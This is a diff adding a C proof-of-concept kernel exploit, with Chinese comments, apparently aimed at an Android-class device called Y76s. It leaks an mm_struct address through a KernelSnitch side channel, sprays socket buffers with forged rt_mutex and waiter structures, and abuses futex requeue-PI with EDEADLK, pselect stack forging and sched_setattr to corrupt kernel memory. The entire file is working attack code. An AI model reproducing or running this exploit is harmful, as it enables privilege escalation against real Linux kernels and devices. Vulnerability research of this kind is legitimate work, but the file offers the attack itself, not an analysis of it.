@@ -1,0 +1,279 @@
+/* y76_poc.c — Y76s 端到端 PoC
+ * 流程：KernelSnitch(0x380) → base=mm&~0x7fff → skb 喷溅 payload
+ *      → EDEADLK → waiter 用 pselect 写 W 的 6 个字段 → sched_setattr 触发
+ * 判据：链干净返回 ⇒ 设备不崩；payload 未落地 / 映射错 ⇒ 崩
+ * 布局（Y76s）：W = bits+0x30 ⇒ W+0 = global word 6, W+0x38 = word 13
+ */
+#define _GNU_SOURCE
+#include <stdio.h>
+#include <string.h>
+#include <unistd.h>
+#include <errno.h>
+#include <stdint.h>
+#include <stdlib.h>
+#include <sched.h>
+#include <pthread.h>
+#include <sys/mman.h>
+#include <sys/socket.h>
+#include <sys/syscall.h>
+#include <sys/un.h>
+#include <sys/uio.h>
+#include <sys/select.h>
+#include <sys/resource.h>
+#include <sys/time.h>
+#include <fcntl.h>
+#include <signal.h>
+#include <sys/wait.h>
+#include <netinet/in.h>
+#include <linux/futex.h>
+#include <time.h>
+#include "kernelsnitch/kernelsnitch.h"
+
+#define NFDS        320
+#define LOCK_OFF    0xef0
+#define W0_OFF      0x2220
+#define SKB_SEND    (32*1024*2)
+
+static volatile uint32_t *f_target,*f_wait,*f_chain;
+static volatile int waiter_ready, owner_started, waiter_waiting, done_edeadlk, waiter_tid, forged, armed;
+static int g_timeout_ms = 3000;
+static int g_delay_us  = 0;
+static uint64_t base, fake_lock, fake_w0;
+static int sv[2];
+
+static long fop(volatile uint32_t *u,int op,uint32_t val,void*to,void*u2,uint32_t v3){
+  return syscall(SYS_futex,u,op,val,to,u2,v3);
+}
+struct sched_attr_k { uint32_t size, sched_policy; uint64_t sched_flags; int32_t sched_nice; uint32_t sched_priority; uint64_t r,d,p; };
+
+static void put_gword(fd_set *in, fd_set *out, fd_set *ex, int w, uint64_t value){
+  int base_bit = w*64, set = base_bit/NFDS, bit = base_bit%NFDS;
+  for (int i=0;i<64;i++){
+    if (!((value>>i)&1ULL)) continue;
+    int b=bit+i; if (b>=NFDS) break;
+    if (set==0) FD_SET(b,in); else if (set==1) FD_SET(b,out); else FD_SET(b,ex);
+  }
+}
+#ifndef MMSZ
+#define MMSZ 0x380
+#endif
+static int g_word = 9;
+static int g_lo = 0, g_hi = 14;
+static int g_pipe[2] = {-1,-1};
+static void pselect_forge(void){
+  /* 关键：pselect 必须阻塞（管道无数据），让栈帧一直保留 */
+  fd_set in,out,ex; FD_ZERO(&in);FD_ZERO(&out);FD_ZERO(&ex);
+  /* 权威映射：bits = W-0x30；word w ↔ W + (w-6)*8
+   *   6 → W+0x00  7 → W+0x08  8 → W+0x10
+   *  12 → W+0x30 13 → W+0x38 14 → W+0x40 */
+  put_gword(&in,&out,&ex,  6, fake_w0);    /* tree_entry.__rb_parent_color */
+  put_gword(&in,&out,&ex,  7, 0);          /* rb_right */
+  put_gword(&in,&out,&ex,  8, 0);          /* rb_left  */
+  put_gword(&in,&out,&ex,  9, 0);          /* pi parent */
+  put_gword(&in,&out,&ex, 10, 0);
+  put_gword(&in,&out,&ex, 11, 0);
+  put_gword(&in,&out,&ex, 12, fake_w0);    /* task */
+  put_gword(&in,&out,&ex, 13, fake_lock);  /* lock ★ */
+  put_gword(&in,&out,&ex, 14, 120);        /* prio */
+  (void)g_lo; (void)g_hi;
+  /* 抬高 max_fds 并把读端放到高 fd 上，再在 ex 里选它 → 阻塞 */
+  int hi = fcntl(0, F_DUPFD, NFDS+16);
+  /* 把所有被选中的 fd 都 dup2 到同一个空管道读端 → 全部"未就绪" → pselect 阻塞 */
+  int hiw = fcntl(0, F_DUPFD, NFDS + 32);
+  if (hiw >= 0) {
+    for (int fd = 0; fd < NFDS; fd++)
+      if (FD_ISSET(fd,&in) || FD_ISSET(fd,&out) || FD_ISSET(fd,&ex)) dup2(g_pipe[0], fd);
+    close(hiw);
+  }
+  int rfd = dup2(g_pipe[0], NFDS - 1);
+  if (rfd >= 0) { FD_SET(NFDS - 1, &ex); }
+  printf("VER:BLK word=%d rfd=%d\n", g_word, rfd); fflush(stdout);
+  armed = 1;   /* ★ 即将进入 pselect */
+  long prc = syscall(SYS_pselect6, NFDS, &in,&out,&ex, NULL, NULL);   /* NULL timeout → 阻塞 */
+  printf("VER:BLK pselect returned ret=%ld errno=%d\n", prc, errno); fflush(stdout);
+  if (hi>=0) close(hi);
+}
+static void *waiter_thread(void *x){
+  (void)x;
+  waiter_tid=gettid();
+  fop(f_chain,FUTEX_LOCK_PI,0,NULL,NULL,0);
+  waiter_ready=1;
+  while(!owner_started) usleep(1000);
+  struct timespec ts; clock_gettime(CLOCK_MONOTONIC,&ts); ts.tv_sec += g_timeout_ms/1000; ts.tv_nsec += (long)(g_timeout_ms%1000)*1000000L; if(ts.tv_nsec>=1000000000L){ts.tv_sec++;ts.tv_nsec-=1000000000L;}
+  waiter_waiting=1;
+  fop(f_wait,FUTEX_WAIT_REQUEUE_PI,0,&ts,(void*)f_target,0);
+  printf("W: futex returned\n"); fflush(stdout);
+  while(!done_edeadlk){ for(volatile int i=0;i<20000;i++); }
+  pselect_forge();
+  forged=1;
+  while(1){ for(volatile int i=0;i<20000;i++); }
+  return NULL;
+}
+static void *owner_thread(void *x){
+  (void)x;
+  fop(f_target,FUTEX_LOCK_PI,0,NULL,NULL,0);
+  while(!waiter_ready) usleep(1000);
+  owner_started=1;
+  fop(f_chain,FUTEX_LOCK_PI,0,NULL,NULL,0);
+  return NULL;
+}
+unsigned long long ks_scan_lo = 0xffffffc000000000ULL;
+unsigned long long ks_scan_hi = 0xffffffc400000000ULL;
+static uint64_t g_win_lo = 0xffffffdc80000000ULL;
+static uint64_t g_win_hi = 0xffffffdf7ffff000ULL;
+int main(int argc, char **argv){
+  if (argc >= 3) { g_win_lo = strtoull(argv[1],0,0); g_win_hi = strtoull(argv[2],0,0); }
+  { const char *a=getenv("KS_SCAN_LO"), *b=getenv("KS_SCAN_HI");
+    if (a) ks_scan_lo=strtoull(a,0,0); if (b) ks_scan_hi=strtoull(b,0,0); }
+  printf("WIN: 0x%llx - 0x%llx\n",(unsigned long long)g_win_lo,(unsigned long long)g_win_hi); fflush(stdout);
+  setvbuf(stdout,NULL,_IONBF,0);
+  if (argc > 1) g_lo = atoi(argv[1]);
+  if (argc > 2) g_hi = atoi(argv[2]);
+  if (argc > 2) g_delay_us  = atoi(argv[2]);
+  printf("VER:SW2 word=%d\n", g_word); fflush(stdout);
+  socketpair(AF_UNIX,SOCK_DGRAM,0,sv);
+  if (pipe(g_pipe) != 0) { perror("pipe"); return 1; }
+  /* ★ 页塑造：fork N 个子进程并用 /proc/<pid>/mem 钉住它们的 mm（mmgrab） */
+  {
+    int nfork = 0, pinned = 0;
+    for (int i = 0; i < nfork; i++) {
+      pid_t c = fork();
+      if (c == 0) { for (;;) pause(); }        /* 子进程常驻 */
+      if (c < 0) break;
+      char path[64]; snprintf(path, sizeof path, "/proc/%d/mem", (int)c);
+      int fd = open(path, O_RDONLY);
+      if (fd >= 0) pinned++;
+    }
+    printf("VER:GROOM forked=%d pinned=%d\n", nfork, pinned); fflush(stdout);
+  }
+  /* ===== 按参考的顺序：子进程做碰撞检测 → 父进程 bruteforce → close 释放 → skb 回收 ===== */
+  size_t mm = (size_t)-1;
+  {
+    struct kernelsnitch_shared_state *ks =
+        kernelsnitch_setup(MMSZ, 3, (size_t)(sysconf(_SC_NPROCESSORS_ONLN)), 4, 0, 0);
+    pid_t lc = fork();
+    if (lc == 0) { kernelsnitch_find_collisions(ks); _exit(0); }
+    char pmpath[64]; snprintf(pmpath, sizeof pmpath, "/proc/%d/mem", (int)lc);
+    int memfd_leak = open(pmpath, O_RDONLY);
+    int st; waitpid(lc, &st, 0);
+    printf("LEAKCHILD pid=%d memfd=%d\\n", (int)lc, memfd_leak); fflush(stdout);
+
+    if (kernelsnitch_found_collisions(ks)) {
+      kernelsnitch_bruteforce(ks);
+      size_t cand = ks->mm_struct;
+      printf("KernelSnitch mm=0x%zx", cand);
+      int aligned = (cand != (size_t)-1) && ((cand & 0x7fff) % MMSZ) == 0;
+      int inmap   = (cand != (size_t)-1) && (cand >= g_win_lo) && (cand < g_win_hi);
+      if (aligned && inmap) { mm = cand; printf("  ACCEPT\\n"); }
+      else printf("  reject (al=%d in=%d)\\n", aligned, inmap);
+      fflush(stdout);
+    } else {
+      printf("collisions failed\\n"); fflush(stdout);
+    }
+    kernelsnitch_cleanup(ks);
+
+    if (mm != (size_t)-1) {
+      base = ((uint64_t)mm) & ~0x7fffULL;
+      /* ---- 构造 skb payload ---- */
+      static char skb[0x10000];
+      memset(skb, 0x41, sizeof skb);
+      uint64_t pl = base - 0xe80;                /* payload_base */
+      fake_lock = pl + LOCK_OFF;
+      fake_w0   = pl + W0_OFF;
+      *(uint64_t*)(skb + LOCK_OFF + 0x00) = 0;              /* wait_lock */
+      *(uint64_t*)(skb + LOCK_OFF + 0x08) = fake_w0;        /* rb_root */
+      *(uint64_t*)(skb + LOCK_OFF + 0x10) = fake_w0;        /* rb_leftmost */
+      *(uint64_t*)(skb + LOCK_OFF + 0x18) = 0;              /* owner */
+      *(uint64_t*)(skb + W0_OFF + 0x00) = 1;                /* rb_parent_color */
+      *(uint64_t*)(skb + W0_OFF + 0x08) = 0;
+      *(uint64_t*)(skb + W0_OFF + 0x10) = 0;
+      *(uint64_t*)(skb + W0_OFF + 0x38) = fake_lock;        /* w0->lock */
+      *(uint64_t*)(skb + W0_OFF + 0x40) = 1000;             /* prio */
+
+      /* ---- pcp shaping ---- */
+      int pcp[2]; socketpair(AF_UNIX, SOCK_STREAM, 0, pcp);
+      send(pcp[0], skb, sizeof skb, 0);
+      for (int i=0;i<4;i++) sched_yield();
+
+      /* ---- 释放被泄漏的 mm ---- */
+      if (memfd_leak >= 0) close(memfd_leak);
+      close(pcp[0]); close(pcp[1]);
+      for (int i=0;i<4;i++) sched_yield();
+
+      /* ---- 回收 ---- */
+      int rv[2]; socketpair(AF_UNIX, SOCK_STREAM, 0, rv);
+      int sndbuf = 1<<20;
+      setsockopt(rv[0], SOL_SOCKET, SO_SNDBUF, &sndbuf, sizeof sndbuf);
+      for (int i=0;i<200;i++) { if (send(rv[0], skb, sizeof skb, MSG_DONTWAIT) <= 0) break; }
+      printf("RECLAIM done lock=0x%llx w0=0x%llx\\n",
+             (unsigned long long)fake_lock, (unsigned long long)fake_w0); fflush(stdout);
+      printf("base=0x%llx lock=0x%llx\\n",
+             (unsigned long long)base, (unsigned long long)fake_lock); fflush(stdout);
+      goto have_page;
+    }
+    return 1;
+  }
+have_page:;
+  /* ★ 直接基于 KernelSnitch 给出的 mm_struct 地址：
+   *   mm+0x00 mmap=0, mm+0x08 mm_rb=0
+   *   mm+0x70 = 0                 → fake_lock+0x00 = wait_lock = 0 ✓
+   *   mm+0x78 = &mmlist           → fake_lock+0x08 = rb_root ✓
+   *   mm+0x80 = &mmlist           → fake_lock+0x10 = rb_leftmost = 合法指针 ✓
+   *   mm+0x88 = 0                 → fake_lock+0x18 = owner = 0 ✓
+   */
+  /* 已在上面的 reclaim 段设置 fake_lock/fake_w0（参考顺序） */
+  printf("base=0x%llx lock=0x%llx w0=0x%llx\n",
+    (unsigned long long)base,(unsigned long long)fake_lock,(unsigned long long)fake_w0); fflush(stdout);
+  /* payload：LOCK 段 + W0 段 */
+  static char buf[SKB_SEND];
+  for (int off=0; off+W0_OFF+0x80 < SKB_SEND; off+=32768){
+    unsigned char *p=(unsigned char*)buf+off;
+    *(uint64_t*)(p+LOCK_OFF+0x00)=0;          /* wait_lock */
+    *(uint64_t*)(p+LOCK_OFF+0x08)=fake_w0;    /* waiters.rb_node */
+    *(uint64_t*)(p+LOCK_OFF+0x10)=fake_w0;    /* rb_leftmost */
+    *(uint64_t*)(p+LOCK_OFF+0x18)=0;          /* owner=NULL */
+    /* ★ 坑3: 伪造 waiter (w0) 的 prio 写 1000（超级不优），
+     *   保证我们的 W(prio=120) 永远是 top waiter → 触发 [11] 分支 */
+    *(uint64_t*)(p+W0_OFF+0x00)=1;            /* w0.__rb_parent_color = 1 (black, no parent) */
+    *(uint64_t*)(p+W0_OFF+0x08)=0;
+    *(uint64_t*)(p+W0_OFF+0x10)=0;
+    *(uint64_t*)(p+W0_OFF+0x30)=0;            /* w0.task = NULL */
+    *(uint64_t*)(p+W0_OFF+0x38)=fake_lock;    /* w0.lock = fake_lock */
+    *(uint64_t*)(p+W0_OFF+0x40)=1000;         /* ★★ w0.prio = 1000 */
+    *(uint64_t*)(p+W0_OFF+0x00)=1;            /* fake_waiter 黑节点 */
+    *(uint64_t*)(p+W0_OFF+0x08)=0;
+    *(uint64_t*)(p+W0_OFF+0x10)=0;
+    *(uint64_t*)(p+W0_OFF+0x38)=fake_lock;    /* fake_waiter->lock */
+  }
+  int sprayed=0;
+  for (int i=0;i<2000;i++){ int s[2]; if(socketpair(AF_UNIX,SOCK_DGRAM,0,s)) break;
+    if (send(s[0],buf,sizeof buf,MSG_DONTWAIT)>0) sprayed++; }
+  printf("sprayed=%d\n",sprayed); fflush(stdout);
+  /* EDEADLK */
+  f_target=mmap(NULL,4096,PROT_READ|PROT_WRITE,MAP_SHARED|MAP_ANONYMOUS,-1,0);
+  f_wait  =mmap(NULL,4096,PROT_READ|PROT_WRITE,MAP_SHARED|MAP_ANONYMOUS,-1,0);
+  f_chain =mmap(NULL,4096,PROT_READ|PROT_WRITE,MAP_SHARED|MAP_ANONYMOUS,-1,0);
+  *f_target=0;*f_wait=0;*f_chain=0;
+  pthread_t tw,to;
+  pthread_create(&tw,NULL,waiter_thread,NULL);
+  pthread_create(&to,NULL,owner_thread,NULL);
+  while(!waiter_waiting||!owner_started) usleep(1000);
+  usleep(100000);
+  long r=fop(f_wait,FUTEX_CMP_REQUEUE_PI,1,(void*)1,(void*)f_target,0);
+  printf("REQUEUE ret=%ld errno=%d\n",r,errno); fflush(stdout);
+  done_edeadlk=1;
+  { int w=0; while(!armed && w<8000){ usleep(1000); w++; } }
+  usleep(200000);   /* 给 pselect 200ms 进入内核并完成拷贝 */
+  printf("forged=%d armed=%d\n",forged,armed); fflush(stdout);
+  usleep(300000);
+  struct sched_attr_k at;
+  for(int i=0;i<8;i++){
+    memset(&at,0,sizeof at); at.size=sizeof at; at.sched_policy=SCHED_BATCH;
+    at.sched_nice=(i%2)?-5:5; errno=0;
+    long sr=syscall(SYS_sched_setattr, waiter_tid, &at, 0);
+    printf("sched_setattr[%d] ret=%ld errno=%d\n",i,sr,errno); fflush(stdout);
+  }
+  printf("SURVIVED\n"); fflush(stdout);
+  sleep(2);
+  return 0;
+}
